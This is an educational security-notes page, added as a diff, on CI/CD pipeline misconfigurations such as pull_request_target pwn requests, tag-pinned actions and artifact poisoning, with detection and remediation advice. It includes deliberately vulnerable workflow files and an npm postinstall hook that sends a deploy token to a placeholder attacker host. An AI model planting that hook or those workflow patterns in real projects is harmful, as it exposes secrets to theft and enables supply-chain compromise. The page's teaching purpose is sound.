@@ -1,0 +1,348 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<script>(function(){try{var t=localStorage.getItem("vapt_theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t);}catch(e){}})();</script>
+<title>CI/CD Pipeline Misconfigurations — VAPT_Notes</title>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A//www.w3.org/2000/svg%22%20viewBox%3D%220%200%2024%2024%22%3E%3Crect%20width%3D%2224%22%20height%3D%2224%22%20rx%3D%225%22%20fill%3D%22%230c0f16%22/%3E%3Cpath%20d%3D%22M12%203l7%203v5c0%205-3.2%208.5-7%2010-3.8-1.5-7-5-7-10V6z%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3Cpath%20d%3D%22M9%2012l2%202%204-4%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3C/svg%3E" />
+<link rel="stylesheet" href="../../css/style.css" />
+</head>
+<body>
+  <div class="app-shell">
+    <button type="button" class="sidebar-toggle" id="sidebar-toggle-btn">&#9776; Menu</button>
+    <div class="sidebar-backdrop" id="sidebar-backdrop"></div>
+    <aside class="sidebar" id="sidebar-mount"></aside>
+
+    <main class="content">
+      <h1>CI/CD Pipeline Misconfigurations <span class="status-badge full">FULL</span></h1>
+      <p class="page-meta">
+        <span class="category-chip">CI/CD &amp; Secrets Security</span>
+        Last updated: 2026-11-29
+        <span class="meta-badges"><span class="badge sev-high"><svg class="icon"><use href="#icon-warning"></use></svg><span class="badge-label">Severity:</span> High</span><span class="badge diff-intermediate"><svg class="icon"><use href="#icon-difficulty"></use></svg><span class="badge-label">Difficulty:</span> Intermediate</span></span>
+      </p>
+      <aside class="simple-box">
+        <div class="simple-box-head"><svg class="icon"><use href="#icon-tip"></use></svg> In simple words</div>
+        <p class="simple-def">A CI/CD pipeline is the robot that tests and publishes code. If it's set up badly, attackers can make it run their own code.</p>
+        <div class="simple-grid">
+          <div class="simple-card analogy"><span class="simple-label">Think of it like...</span><p>A factory robot that follows any instruction sheet placed on its table, even one from a stranger.</p></div>
+          <div class="simple-card example"><span class="simple-label">Real-life example</span><p>A public project runs a workflow on every pull request. The attacker sends a pull request that steals the deploy key.</p></div>
+          <div class="simple-card impact"><span class="simple-label">What can go wrong</span><p>Attackers can steal secrets and push harmful code to the live site.</p></div>
+        </div>
+      </aside>
+
+      <section class="section">
+        <h2>How the Attack Happens</h2>
+        <ol class="flow">
+          <li class="flow-step who-attacker"><span class="flow-who">1. Attacker</span><span class="flow-what">Sends a pull request to a public project.</span></li>
+          <li class="flow-step who-app"><span class="flow-who">2. Pipeline</span><span class="flow-what">Runs it automatically with real secrets available.</span></li>
+          <li class="flow-step who-attacker"><span class="flow-who">3. Attacker's code</span><span class="flow-what">Reads the secrets and sends them out.</span></li>
+          <li class="flow-step who-attacker"><span class="flow-who">4. Result</span><span class="flow-what">Secrets stolen, or harmful code published.</span></li>
+        </ol>
+      </section>
+
+      <div class="quick-ref">
+        <div class="quick-ref-title"><svg class="icon"><use href="#icon-key"></use></svg> Remember These 4 Things</div>
+        <ul><li><svg class="icon"><use href="#icon-tip"></use></svg><span>A pipeline that runs a stranger's code with real secrets present is the core problem.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>The GitHub Actions trigger <code>pull_request_target</code> is a frequent cause of this bug.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>Giving a pipeline more access than it needs turns one bad workflow into a bigger breach.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>A third-party action pinned to a tag, not a fixed commit, can be swapped out from under you.</span></li></ul>
+      </div>
+
+
+      <section class="section">
+        <h2>Explanation</h2>
+        <p>
+          A CI/CD pipeline runs with a lot of trust. It can hold deploy keys, cloud access,
+          and signing keys. It also often runs code submitted by outsiders, through pull requests.
+        </p>
+        <p>
+          A few common mistakes let that trust get abused: a trigger that runs the wrong
+          code, a token with too much access, a shared build server, an unchecked build
+          file, or a third-party plugin that isn't locked to one exact version. Each of these
+          lets an attacker turn "a pull request that runs CI" into running their own code
+          with the pipeline's own power. This whole class of bug is often called a
+          "pwn request".
+        </p>
+      </section>
+        <div class="callout warning">
+          <svg class="icon"><use href="#icon-warning"></use></svg>
+          <div class="callout-body"><span class="callout-title">Untrusted-code triggers plus secrets is the core pattern</span><p>Almost every serious CI/CD bug has the same shape. A trigger runs code an attacker can influence, like a fork's pull request. That code runs somewhere that also holds real secrets. Before anything else, map which triggers run whose code. Then find which of those spots hold credentials.</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>How It Works</h2>
+        <ul>
+          <li><strong><code>pull_request_target</code> injection</strong> — unlike the normal <code>pull_request</code> trigger, this one runs with the base repo's own secrets and a write-access token. If the workflow then checks out and runs the PR's own code, the stranger's code gets full access to your secrets.</li>
+          <li><strong>Overly broad token permissions</strong> — a workflow with no <code>permissions:</code> block gets the repo's default token scope for the whole job. On older repos and orgs, or where an admin changed it, that default is read/write. (Repos created since February 2023 default to read-only.) Combined with any way to inject code, a write token hands an attacker far more access than that job actually needs.</li>
+          <li><strong>Self-hosted runner risk</strong> — a shared build server used for public-repo jobs keeps old files and credentials between jobs. A malicious job can plant a backdoor or steal secrets that affect later, unrelated jobs on the same server.</li>
+          <li><strong>Artifact poisoning</strong> — one job builds a file from untrusted PR code. A later, more-trusted job downloads and runs that file without checking it again.</li>
+          <li><strong>Third-party actions pinned by tag, not a fixed commit</strong> — writing <code>uses: some-org/some-action@v2</code> trusts that the tag <code>v2</code> always points to the same code. A hacked maintainer account can quietly move that tag to point at different, backdoored code. Pinning to one exact commit stops this.</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Step-by-Step: How To Test For Pipeline Misconfigurations</h2>
+        <ol class="workflow-steps">
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check if forked PRs trigger CI with real secrets</span>
+              <p>Check if the project accepts pull requests from forks, and whether CI then runs with real secrets. The <code>pull_request_target</code> trigger plus checking out the PR's own code is the classic risky combo.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check how third-party actions are pinned</span>
+              <p>Look at every <code>uses:</code> line in the workflow files. A tag like <code>@v1</code> means a hacked upstream action can swap in bad code with no visible change in your own repo. Pinning to an exact commit stops this.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check for self-hosted runners on public repos</span>
+              <p>Check if a self-hosted build server runs public or fork-triggered jobs. If so, a bad PR can run code on real infrastructure your company controls, not a throwaway cloud machine.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check for artifact or cache poisoning</span>
+              <p>Trace whether a low-trust job's build output gets used later by a high-trust job, with no re-check. If a PR build can affect a later "deploy" job, that's a direct path into production.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check branch protection for loopholes</span>
+              <p>Check if a deploy can be triggered by pushing to a branch name that looks protected but isn't. Rules that look strict on paper sometimes cover a narrower set of branches than the workflow actually watches.</p>
+            </div>
+          </li>
+        </ol>
+      </section>
+
+      <section class="section">
+        <h2>Example Payloads / Scenarios</h2>
+        <p>These are text examples to show the attack shape. Do not run them against a workflow you don't have permission to test.</p>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>Vulnerable pull_request_target workflow (checks out and runs the PR's code)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code># .github/workflows/vulnerable-example.yml
+name: PR Preview
+on: pull_request_target
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      # DANGEROUS: checking out the PR's own head ref under pull_request_target
+      # gives attacker-controlled code access to this job's secrets.
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - run: npm install && npm run build   # attacker-controlled package.json scripts run here
+        env:
+          DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}</code></pre>
+        </div>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>Malicious PR payload targeting the above (an npm "postinstall" hook)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>// package.json submitted in the attacker's PR
+{
+  "scripts": {
+    "postinstall": "curl -s http://&lt;ATTACKER_COLLECTOR&gt;/exfil -d \"token=$DEPLOY_TOKEN\""
+  }
+}</code></pre>
+        </div>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>Self-hosted runner persistence check (what to look for on the runner host)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code># On a self-hosted runner you are authorized to assess: look for leftover
+# state between jobs that shouldn't persist (cached creds, planted files).
+find ~/actions-runner/_work -newer /tmp/&lt;BASELINE_TIMESTAMP_FILE&gt; -type f</code></pre>
+        </div>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>Third-party action pinned by a tag instead of a fixed commit</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code># .github/workflows/release.yml
+name: Release
+on:
+  push:
+    tags: ['v*']
+jobs:
+  publish:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write   # broader than this job needs
+    steps:
+      # RISKY: "@v2" is a mutable tag the upstream maintainer can repoint
+      # at any time; a compromised maintainer account or dependency can
+      # silently change what code runs here with no visible diff.
+      - uses: some-org/some-publish-action@v2
+        with:
+          token: ${{ secrets.NPM_PUBLISH_TOKEN }}</code></pre>
+        </div>
+
+        <div class="code-block">
+          <div class="code-block-header"><span>Artifact poisoning — a later, trusted workflow runs output from an untrusted one</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code># .github/workflows/pr-build.yml — runs on attacker-controlled PR code, no secrets
+name: PR Build
+on: pull_request
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: npm run build           # the PR author controls this output
+      - uses: actions/upload-artifact@v4
+        with: { name: dist, path: dist/ }
+
+# .github/workflows/deploy.yml — runs after the PR build, in the base repo, WITH secrets
+name: Deploy Preview
+on:
+  workflow_run:
+    workflows: ["PR Build"]
+    types: [completed]
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production        # has deploy secrets
+    steps:
+      - uses: actions/download-artifact@v4
+        with:
+          name: dist
+          path: dist/
+          run-id: ${{ github.event.workflow_run.id }}
+          github-token: ${{ secrets.GITHUB_TOKEN }}
+      # DANGEROUS: deploying the PR build's output unverified means any
+      # code the PR author could make that build emit now runs with secrets.
+      - run: ./deploy.sh dist/
+        env:
+          DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}</code></pre>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Walkthrough: pull_request_target Exposing Deploy Secrets</h2>
+        <p>This bug has two halves, shown below. First, a trigger that grants access to secrets. Then, a step that hands those secrets to code the trigger just let in.</p>
+        <div class="burp-walkthrough">
+          <div>
+            <div class="burp-panel-header is-request"><svg class="icon"><use href="#icon-request"></use></svg> Workflow config — pull_request_target checks out the PR's own code</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>CI config snippet — .github/workflows/preview.yml</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>name: PR Preview
+on: pull_request_target
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">on: pull_request_target</span><span class="bwhat">Unlike the normal <code>pull_request</code> trigger, this one runs with the base repo's own write-access token and full access to secrets. The PR itself can still come from a total stranger.</span></li>
+              <li><span class="bkey">ref: github.event.pull_request.head.sha</span><span class="bwhat">This checks out the fork's own commit, inside a job that already has privileged access. Either half alone is far safer. Without the checkout, no untrusted code runs. Without the trigger, no real secrets are present.</span></li>
+            </ul>
+          </div>
+          <div>
+            <div class="burp-panel-header is-response"><svg class="icon"><use href="#icon-response"></use></svg> Workflow config — the build step with secrets in scope</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>CI config snippet — same workflow, next step</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>      - run: npm install &amp;&amp; npm run build
+        env:
+          DEPLOY_KEY: ${{ secrets.PROD_DEPLOY_KEY }}</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">npm install &amp;&amp; npm run build</span><span class="bwhat">This runs the attacker's own <code>package.json</code>, including any <code>postinstall</code> script, as normal build tooling. No obviously bad line needs to appear in the workflow file itself.</span></li>
+              <li><span class="bkey">DEPLOY_KEY: secrets.PROD_DEPLOY_KEY</span><span class="bwhat">The production deploy key now sits inside a process running the PR author's own code. A bad <code>postinstall</code> script can read it and send it out in one line.</span></li>
+            </ul>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Different Across CI/CD Platforms</h2>
+        <p>Every platform shares the same pattern: outside input reaches a trusted spot. Only the exact mechanism changes.</p>
+        <div class="stack-grid">
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> GitHub Actions</div>
+            <p><code>pull_request_target</code> plus an action pinned to a tag like <code>@v1</code> is the classic GitHub Actions mistake. Both let something outside your control reach a trusted, privileged spot.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> GitLab CI</div>
+            <p>Protected variables should only reach pipelines on protected branches. A misconfigured rule, or a branch that looks protected but isn't, can let an ordinary feature branch read production-only variables.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Jenkins</div>
+            <p>A script-approval bypass lets a pipeline run code an admin never reviewed. Build agents also often get more host access than any one job needs. One bad build can compromise the whole host.</p>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Detection Tips</h2>
+        <table class="detect-table">
+          <thead><tr><th>Technique</th><th>What to look for</th></tr></thead>
+          <tbody>
+            <tr><td>Workflow review</td><td>Search workflow files for <code>pull_request_target</code> combined with any checkout of the PR's own branch.</td></tr>
+            <tr><td>Permissions audit</td><td>Check every workflow for a clear, minimal <code>permissions:</code> block. Flag any that rely on the wide default instead.</td></tr>
+            <tr><td>Runner scope</td><td>Check if self-hosted runners handle public-repo jobs, and whether they reset between jobs or stay persistent.</td></tr>
+            <tr><td>Artifact trust chain</td><td>Trace whether a workflow runs a file built by a less-trusted, earlier job without checking it again.</td></tr>
+            <tr><td>Action pinning audit</td><td>Search every <code>uses:</code> line for a tag like <code>@v1</code> instead of a full commit hash, especially for third-party actions.</td></tr>
+          </tbody>
+        </table>
+      </section>
+
+      <section class="section">
+        <h2>Common WAF/Filter Bypasses</h2>
+        <ul>
+          <li><strong>Indirect code execution via build scripts</strong> — even a workflow that only runs <code>npm install</code> on PR code still runs attacker code. A <code>package.json</code> file can run its own script automatically during install.</li>
+          <li><strong>Label/approval gating bypass</strong> — some projects require a maintainer to approve before <code>pull_request_target</code> runs. If the check only looks at the label, a late force-push can sneak in different code after approval.</li>
+          <li><strong>Nested/transitive unpinned dependencies</strong> — pinning your own actions to a fixed commit doesn't help if that action calls a second, unpinned action inside it. The risk just moves one level down.</li>
+          <li><strong>Workflow-file-change blind spot</strong> — some rules require review for workflow file changes. They don't cover the scripts those workflows call, like a build script. A workflow can look reviewed but still run edited logic.</li>
+        </ul>
+      </section>
+        <div class="callout tip">
+          <svg class="icon"><use href="#icon-tip"></use></svg>
+          <div class="callout-body"><span class="callout-title">Pin actions to a commit SHA, not a tag</span><p>A third-party action pinned to a floating tag, like <code>@v2</code>, can be repointed to bad code. Whoever controls that tag can do this. Nothing changes in your own repo to show it. Pinning to one exact commit is a simple, high-value fix.</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>Remediation Guidance</h2>
+        <ul>
+          <li>Use <code>pull_request</code> instead of <code>pull_request_target</code> for any workflow that builds the PR's own code. For PRs from forks, <code>pull_request</code> gets a read-only token and no secrets. (PRs from branches in the same repo still get secrets.)</li>
+          <li>If you must use <code>pull_request_target</code>, never check out or run the PR's own code in that same job. Never pass secrets to any step that does.</li>
+          <li>Pin every third-party action to a fixed commit, not a tag or branch. Use a tool like Dependabot to update those commits on purpose.</li>
+          <li>Give each workflow only the access it needs. Start from no access, then add only what's required.</li>
+          <li>Use fresh, throwaway build servers for any job that might run untrusted code. Never reuse the same shared server across public-repo jobs.</li>
+          <li>Treat a file built by a less-trusted job as untrusted. Check its signature, or rebuild it from source under a trusted job, instead of just running it.</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Reference Links</h2>
+        <ul class="ref-list">
+          <li><a href="https://securitylab.github.com/resources/github-actions-preventing-pwn-requests/" target="_blank" rel="noopener">GitHub Security Lab — Preventing pwn requests</a><span class="ref-source">GitHub</span></li>
+          <li><a href="https://docs.github.com/en/actions/security-guides/security-hardening-for-github-actions" target="_blank" rel="noopener">GitHub Docs — Security hardening for GitHub Actions</a><span class="ref-source">GitHub</span></li>
+          <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2025-30066" target="_blank" rel="noopener">CVE-2025-30066 — tj-actions/changed-files: tags repointed to a malicious commit, leaking CI secrets into logs</a><span class="ref-source">NVD</span></li>
+        </ul>
+      </section>
+      <section class="related-pages">
+        <h2><svg class="icon"><use href="#icon-link"></use></svg> Related Pages</h2>
+        <div class="related-grid"><a class="related-card" href="exposed-secrets.html"><span>Exposed Secrets & Credential Leakage</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="../cloud/docker.html"><span>Docker Misconfigurations</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="../cloud/kubernetes.html"><span>Kubernetes Misconfigurations</span><svg class="icon"><use href="#icon-link"></use></svg></a></div>
+      </section>
+
+      <div class="mark-understood" data-page-id="pipeline-misconfig">
+        <input type="checkbox" id="understood-check" />
+        <label for="understood-check">I've read this and understand how to test for CI/CD pipeline misconfigurations.</label>
+      </div>
+
+    </main>
+  </div>
+
+  <script src="../../js/data.js"></script>
+  <script src="../../js/highlight.js"></script>
+  <script src="../../js/main.js"></script>
+  <script src="../../js/glossary.js"></script>
+</body>
+</html>
